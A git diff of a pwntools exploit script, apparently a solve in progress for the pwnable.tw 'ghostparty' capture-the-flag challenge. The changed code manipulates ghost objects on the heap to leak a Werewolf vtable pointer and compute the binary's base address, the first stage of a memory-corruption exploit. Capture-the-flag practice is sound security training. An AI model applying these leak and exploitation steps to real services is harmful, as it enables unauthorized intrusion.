@@ -7,10 +7,7 @@ libc = ELF('libc_64.so.6', checksec=0)
 if len(argv) >= 2 and argv[1] == '-r':
   p = remote('chall.pwnable.tw', 10401)
 else:
-  p = process(
-    ['/glibc/2.23/64/lib/ld-2.23.so', './ghostparty'],
-    env={'LD_PRELOAD': 'libc_64.so.6'}
-  )
+  p = process('./ghostparty', env={'LD_PRELOAD': 'libc_64.so.6'})
 s = lambda x, r="" : \
   p.sendafter(r, x) if r else p.send(x)
 sl = lambda x, r="" : \
@@ -29,6 +26,7 @@ class Ghost(enum.Enum):
   ALAN = enum.auto()
 
 def ghost_add(name, age, message, ghost: Ghost, *args):
+  log.info(f'ghost_add({str(ghost)})')
   sl(b'1', b'Your choice :')
   sl(name.encode(), b':')
   sl(str(age).encode(), b':')
@@ -55,13 +53,13 @@ def ghost_remove(index):
 def ghost_exit():
   sl(b'5', b'Your choice :')
 
-ghost_add('a', 1, 'a', Ghost.VAMPIRE, b'A'*0x68, 3)
-#heap_base = int.from_bytes(ghost_info(0).split(b' : ')[-1][:-1], 'little')#-0x12dc0
-#log.info("Leaked heap base: %#lx" % heap_base)
-
-#ghost_add('a', 1, 'a', Ghost.WEREWOLF, 0, 1)
-#vtable_leak = int.from_bytes(ghost_info(0).split(b' : ')[-1][:-1], 'little')
-#print(hex(vtable_leak))
+ghost_add('A', 1, 'B', Ghost.VAMPIRE, b'A'*0x60, 3)
+ghost_add('B', 1, 'B', Ghost.WEREWOLF, 1, 1)
+vtable_leak = int.from_bytes(ghost_info(0).split(b'\n')[-2].lstrip(b'Blood : '), 'little')
+# leak - Werewolf_vtable @ .data.rel.ro+0x210b98
+base_addr = vtable_leak-0x210b98
+log.info(f'vtable_leak: {hex(vtable_leak)}')
+log.info(f'base_addr: {hex(base_addr)}')
 
 p.interactive()
 
